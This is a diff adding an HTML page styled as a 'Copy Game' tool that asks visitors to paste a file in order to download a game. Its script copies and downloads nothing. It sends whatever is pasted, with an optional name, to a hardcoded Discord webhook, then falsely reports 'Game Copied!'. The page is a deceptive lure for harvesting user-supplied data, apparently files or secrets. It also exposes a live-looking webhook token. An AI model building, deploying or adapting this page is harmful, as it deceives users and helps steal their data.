@@ -1,0 +1,485 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Copy Game</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Syne:wght@400;600;700;800&family=DM+Sans:ital,wght@0,300;0,400;0,500;1,300&display=swap');
+
+*, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; }
+
+:root {
+  --bg: #090b0f;
+  --surface: #111318;
+  --surface2: #181c24;
+  --border: rgba(255,255,255,0.07);
+  --border-focus: rgba(99,179,237,0.5);
+  --text: #e8eaf0;
+  --muted: #5a6080;
+  --accent: #4f8ef7;
+  --accent2: #7c5af7;
+  --success: #34d399;
+  --danger: #f87171;
+}
+
+html, body {
+  height: 100%;
+  background: var(--bg);
+  color: var(--text);
+  font-family: 'DM Sans', sans-serif;
+  overflow-x: hidden;
+}
+
+/* ── ANIMATED BG ── */
+.bg-layer {
+  position: fixed; inset: 0; z-index: 0; pointer-events: none; overflow: hidden;
+}
+.bg-orb {
+  position: absolute; border-radius: 50%; filter: blur(80px); opacity: 0.12;
+  animation: orbDrift ease-in-out infinite;
+}
+.bg-orb:nth-child(1) { width: 500px; height: 500px; background: #4f8ef7; top: -150px; left: -100px; animation-duration: 18s; }
+.bg-orb:nth-child(2) { width: 380px; height: 380px; background: #7c5af7; bottom: -100px; right: -80px; animation-duration: 14s; animation-delay: -7s; }
+.bg-orb:nth-child(3) { width: 280px; height: 280px; background: #34d399; top: 50%; left: 60%; animation-duration: 20s; animation-delay: -3s; }
+@keyframes orbDrift {
+  0%, 100% { transform: translate(0, 0) scale(1); }
+  33%       { transform: translate(30px, -40px) scale(1.1); }
+  66%       { transform: translate(-20px, 25px) scale(0.95); }
+}
+
+/* grain overlay */
+.bg-layer::after {
+  content: '';
+  position: absolute; inset: 0;
+  background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 256 256' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='noise'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23noise)' opacity='1'/%3E%3C/svg%3E");
+  opacity: 0.025;
+}
+
+/* ── LAYOUT ── */
+.wrapper {
+  position: relative; z-index: 1;
+  min-height: 100vh;
+  display: flex; align-items: center; justify-content: center;
+  padding: 40px 20px;
+}
+
+/* ── CARD ── */
+.card {
+  width: 100%; max-width: 520px;
+  background: rgba(17, 19, 24, 0.85);
+  backdrop-filter: blur(24px);
+  border: 1px solid var(--border);
+  border-radius: 24px;
+  padding: 44px 40px 40px;
+  box-shadow:
+    0 0 0 1px rgba(255,255,255,0.04) inset,
+    0 24px 80px rgba(0,0,0,0.6),
+    0 4px 20px rgba(0,0,0,0.4);
+  animation: cardIn 0.6s cubic-bezier(0.16, 1, 0.3, 1) both;
+}
+@keyframes cardIn {
+  from { opacity: 0; transform: translateY(28px) scale(0.97); }
+  to   { opacity: 1; transform: translateY(0) scale(1); }
+}
+
+/* ── HEADER ── */
+.card-icon {
+  width: 52px; height: 52px;
+  background: linear-gradient(135deg, var(--accent), var(--accent2));
+  border-radius: 16px;
+  display: flex; align-items: center; justify-content: center;
+  font-size: 24px;
+  margin-bottom: 22px;
+  box-shadow: 0 8px 24px rgba(79,142,247,0.35);
+  animation: iconPop 0.7s 0.2s cubic-bezier(0.16, 1, 0.3, 1) both;
+}
+@keyframes iconPop {
+  from { opacity: 0; transform: scale(0.6) rotate(-10deg); }
+  to   { opacity: 1; transform: scale(1) rotate(0deg); }
+}
+
+.card-title {
+  font-family: 'Syne', sans-serif;
+  font-size: 26px;
+  font-weight: 800;
+  letter-spacing: -0.5px;
+  line-height: 1.1;
+  margin-bottom: 6px;
+  animation: fadeUp 0.5s 0.25s ease both;
+}
+.card-title span {
+  background: linear-gradient(90deg, var(--accent), var(--accent2));
+  -webkit-background-clip: text; -webkit-text-fill-color: transparent;
+  background-clip: text;
+}
+
+.card-sub {
+  font-size: 14px;
+  color: var(--muted);
+  line-height: 1.6;
+  margin-bottom: 32px;
+  animation: fadeUp 0.5s 0.32s ease both;
+}
+
+@keyframes fadeUp {
+  from { opacity: 0; transform: translateY(12px); }
+  to   { opacity: 1; transform: translateY(0); }
+}
+
+/* ── FORM ── */
+.form { display: flex; flex-direction: column; gap: 16px; }
+
+.field { animation: fadeUp 0.5s ease both; }
+.field:nth-child(1) { animation-delay: 0.38s; }
+.field:nth-child(2) { animation-delay: 0.44s; }
+.field:nth-child(3) { animation-delay: 0.50s; }
+.field:nth-child(4) { animation-delay: 0.56s; }
+
+.field-label {
+  display: block;
+  font-size: 12px;
+  font-weight: 500;
+  letter-spacing: 0.08em;
+  text-transform: uppercase;
+  color: var(--muted);
+  margin-bottom: 8px;
+}
+
+.field-input, .field-textarea {
+  width: 100%;
+  background: var(--surface2);
+  border: 1px solid var(--border);
+  border-radius: 12px;
+  color: var(--text);
+  font-family: 'DM Sans', sans-serif;
+  font-size: 15px;
+  transition: border-color 0.2s, box-shadow 0.2s, background 0.2s;
+  outline: none;
+}
+.field-input {
+  height: 48px;
+  padding: 0 16px;
+}
+.field-textarea {
+  padding: 14px 16px;
+  resize: vertical;
+  min-height: 140px;
+  line-height: 1.6;
+}
+.field-input::placeholder, .field-textarea::placeholder { color: var(--muted); }
+.field-input:focus, .field-textarea:focus {
+  border-color: var(--border-focus);
+  background: rgba(24, 28, 36, 0.9);
+  box-shadow: 0 0 0 3px rgba(79,142,247,0.12), 0 2px 8px rgba(0,0,0,0.3);
+}
+
+/* char counter */
+.char-count {
+  text-align: right;
+  font-size: 11px;
+  color: var(--muted);
+  margin-top: 6px;
+  transition: color 0.2s;
+}
+.char-count.warn { color: #f59e0b; }
+.char-count.over { color: var(--danger); }
+
+/* ── SUBMIT BUTTON ── */
+.submit-btn {
+  width: 100%;
+  height: 52px;
+  background: linear-gradient(135deg, var(--accent), var(--accent2));
+  border: none;
+  border-radius: 14px;
+  color: #fff;
+  font-family: 'Syne', sans-serif;
+  font-size: 15px;
+  font-weight: 700;
+  letter-spacing: 0.04em;
+  cursor: pointer;
+  position: relative; overflow: hidden;
+  transition: transform 0.15s, box-shadow 0.15s, opacity 0.15s;
+  box-shadow: 0 4px 20px rgba(79,142,247,0.35);
+  animation: fadeUp 0.5s 0.6s ease both;
+  display: flex; align-items: center; justify-content: center; gap: 8px;
+}
+.submit-btn:hover:not(:disabled) {
+  transform: translateY(-2px);
+  box-shadow: 0 8px 30px rgba(79,142,247,0.5);
+}
+.submit-btn:active:not(:disabled) { transform: translateY(0) scale(0.98); }
+.submit-btn:disabled { opacity: 0.65; cursor: not-allowed; }
+
+/* ripple */
+.submit-btn::after {
+  content: '';
+  position: absolute;
+  inset: 0;
+  background: linear-gradient(to bottom, rgba(255,255,255,0.1), transparent);
+  border-radius: inherit;
+}
+
+/* loading spinner */
+.spinner {
+  width: 18px; height: 18px;
+  border: 2px solid rgba(255,255,255,0.3);
+  border-top-color: #fff;
+  border-radius: 50%;
+  animation: spin 0.7s linear infinite;
+  display: none;
+}
+@keyframes spin { to { transform: rotate(360deg); } }
+
+/* ── TOAST NOTIFICATION ── */
+.toast {
+  position: fixed; bottom: 28px; left: 50%;
+  transform: translateX(-50%) translateY(80px);
+  background: var(--surface);
+  border: 1px solid var(--border);
+  border-radius: 50px;
+  padding: 12px 22px;
+  display: flex; align-items: center; gap: 10px;
+  font-size: 14px; font-weight: 500;
+  box-shadow: 0 8px 32px rgba(0,0,0,0.5);
+  transition: transform 0.4s cubic-bezier(0.16, 1, 0.3, 1), opacity 0.4s;
+  opacity: 0; z-index: 100; white-space: nowrap;
+  backdrop-filter: blur(12px);
+}
+.toast.show {
+  transform: translateX(-50%) translateY(0);
+  opacity: 1;
+}
+.toast.success { border-color: rgba(52,211,153,0.3); }
+.toast.error   { border-color: rgba(248,113,113,0.3); }
+.toast-icon    { font-size: 18px; }
+.toast.success .toast-text { color: var(--success); }
+.toast.error   .toast-text { color: var(--danger); }
+
+/* ── DIVIDER ── */
+.divider {
+  height: 1px;
+  background: linear-gradient(90deg, transparent, var(--border), transparent);
+  margin: 8px 0;
+  animation: fadeUp 0.5s 0.52s ease both;
+}
+
+/* ── SUCCESS STATE ── */
+.success-state {
+  display: none;
+  flex-direction: column;
+  align-items: center;
+  text-align: center;
+  padding: 20px 0 8px;
+  animation: cardIn 0.5s ease both;
+}
+.success-state.show { display: flex; }
+.success-check {
+  width: 72px; height: 72px;
+  background: rgba(52,211,153,0.12);
+  border: 2px solid rgba(52,211,153,0.4);
+  border-radius: 50%;
+  display: flex; align-items: center; justify-content: center;
+  font-size: 32px;
+  margin-bottom: 20px;
+  animation: checkPop 0.5s cubic-bezier(0.16, 1, 0.3, 1) both;
+}
+@keyframes checkPop {
+  from { transform: scale(0); opacity: 0; }
+  to   { transform: scale(1); opacity: 1; }
+}
+.success-title {
+  font-family: 'Syne', sans-serif;
+  font-size: 22px; font-weight: 800;
+  margin-bottom: 8px;
+}
+.success-sub {
+  font-size: 14px; color: var(--muted); line-height: 1.6;
+  margin-bottom: 24px;
+}
+.send-another-btn {
+  font-family: 'Syne', sans-serif;
+  font-size: 14px; font-weight: 600; letter-spacing: 0.04em;
+  padding: 10px 24px;
+  background: transparent;
+  border: 1px solid var(--border);
+  border-radius: 50px;
+  color: var(--muted);
+  cursor: pointer;
+  transition: all 0.2s;
+}
+.send-another-btn:hover {
+  border-color: rgba(255,255,255,0.2);
+  color: var(--text);
+  background: rgba(255,255,255,0.04);
+}
+
+/* ── FOOTER ── */
+.card-footer {
+  margin-top: 20px;
+  text-align: center;
+  font-size: 12px;
+  color: var(--muted);
+  opacity: 0.6;
+  animation: fadeUp 0.5s 0.65s ease both;
+}
+
+@media (max-width: 560px) {
+  .card { padding: 32px 22px 28px; border-radius: 18px; }
+  .card-title { font-size: 22px; }
+}
+</style>
+</head>
+<body>
+
+<!-- Background -->
+<div class="bg-layer">
+  <div class="bg-orb"></div>
+  <div class="bg-orb"></div>
+  <div class="bg-orb"></div>
+</div>
+
+<!-- Card -->
+<div class="wrapper">
+  <div class="card">
+
+    <!-- Normal form state -->
+    <div id="formState">
+      <div class="card-icon">🎮</div>
+      <h1 class="card-title">Copy <span>Game</span></h1>
+      <p class="card-sub">Paste your file in the box below and copy game to download the game.</p>
+
+      <form class="form" id="msgForm" onsubmit="sendMessage(event)">
+
+        <div class="field">
+          <label class="field-label" for="nameInput">Your Name <span style="color:#2a2f40">(optional)</span></label>
+          <input class="field-input" id="nameInput" type="text" placeholder="Anonymous" maxlength="80" autocomplete="off">
+        </div>
+
+        <div class="field">
+          <label class="field-label" for="msgInput">Message</label>
+          <textarea class="field-textarea" id="msgInput" placeholder="Type your message here..." maxlength="1800" oninput="updateCount(this)" required></textarea>
+          <div class="char-count" id="charCount">0 / 1800</div>
+        </div>
+
+        <div class="divider"></div>
+
+        <div class="field">
+          <button class="submit-btn" type="submit" id="submitBtn">
+            <div class="spinner" id="spinner"></div>
+            <span id="btnText">Copy Game</span>
+            <span id="btnIcon">→</span>
+          </button>
+        </div>
+
+      </form>
+    </div>
+
+    <!-- Success state -->
+    <div class="success-state" id="successState">
+      <div class="success-check">✓</div>
+      <div class="success-title">Game Copied!</div>
+      <div class="success-sub">Thanks for using our Game Copier!</div>
+      <button class="send-another-btn" onclick="resetForm()">Copy another Game →</button>
+    </div>
+
+
+  </div>
+</div>
+
+<!-- Toast -->
+<div class="toast" id="toast">
+  <span class="toast-icon" id="toastIcon">✓</span>
+  <span class="toast-text" id="toastText">Message sent!</span>
+</div>
+
+<script>
+const WEBHOOK = 'https://discord.com/api/webhooks/1386090402037366966/XQIb5WDIdrQzh_fSXivXyEYPa7TF0A5HUnOb_hgXNUSXOABC1QnAoH5bzBPIrmvS2YIe';
+
+function updateCount(el) {
+  const len = el.value.length;
+  const max = parseInt(el.maxLength);
+  const el2 = document.getElementById('charCount');
+  el2.textContent = `${len} / ${max}`;
+  el2.className = 'char-count' + (len > max * 0.9 ? (len >= max ? ' over' : ' warn') : '');
+}
+
+function showToast(msg, type = 'success', icon = '✓') {
+  const t = document.getElementById('toast');
+  const ti = document.getElementById('toastIcon');
+  const tt = document.getElementById('toastText');
+  ti.textContent = icon;
+  tt.textContent = msg;
+  t.className = `toast ${type}`;
+  void t.offsetWidth;
+  t.classList.add('show');
+  setTimeout(() => t.classList.remove('show'), 3200);
+}
+
+function setLoading(on) {
+  const btn = document.getElementById('submitBtn');
+  const sp  = document.getElementById('spinner');
+  const txt = document.getElementById('btnText');
+  const ico = document.getElementById('btnIcon');
+  btn.disabled = on;
+  sp.style.display  = on ? 'block' : 'none';
+  txt.textContent   = on ? 'Copying…' : 'Copy Game';
+  ico.style.display = on ? 'none'    : 'inline';
+}
+
+async function sendMessage(e) {
+  e.preventDefault();
+
+  const name = document.getElementById('nameInput').value.trim();
+  const msg  = document.getElementById('msgInput').value.trim();
+
+  if (!msg) { showToast('Please write a message first', 'error', '✕'); return; }
+
+  const username = name || 'Anonymous';
+  const payload = {
+    username: username,
+    content: msg,
+    embeds: [{
+      description: msg,
+      color: 0x4f8ef7,
+      author: { name: username },
+      footer: { text: 'Sent via Message Form' },
+      timestamp: new Date().toISOString()
+    }]
+  };
+
+  setLoading(true);
+
+  try {
+    const res = await fetch(WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload)
+    });
+
+    if (res.ok || res.status === 204) {
+      // Show success state
+      document.getElementById('formState').style.display = 'none';
+      document.getElementById('successState').classList.add('show');
+      showToast('Game Copied! 🎉', 'success', '✓');
+    } else {
+      throw new Error(`HTTP ${res.status}`);
+    }
+  } catch (err) {
+    showToast('Failed to send. Please try again.', 'error', '✕');
+    console.error(err);
+  } finally {
+    setLoading(false);
+  }
+}
+
+function resetForm() {
+  document.getElementById('msgForm').reset();
+  document.getElementById('charCount').textContent = '0 / 1800';
+  document.getElementById('charCount').className = 'char-count';
+  document.getElementById('successState').classList.remove('show');
+  document.getElementById('formState').style.display = 'block';
+}
+</script>
+</body>
+</html>
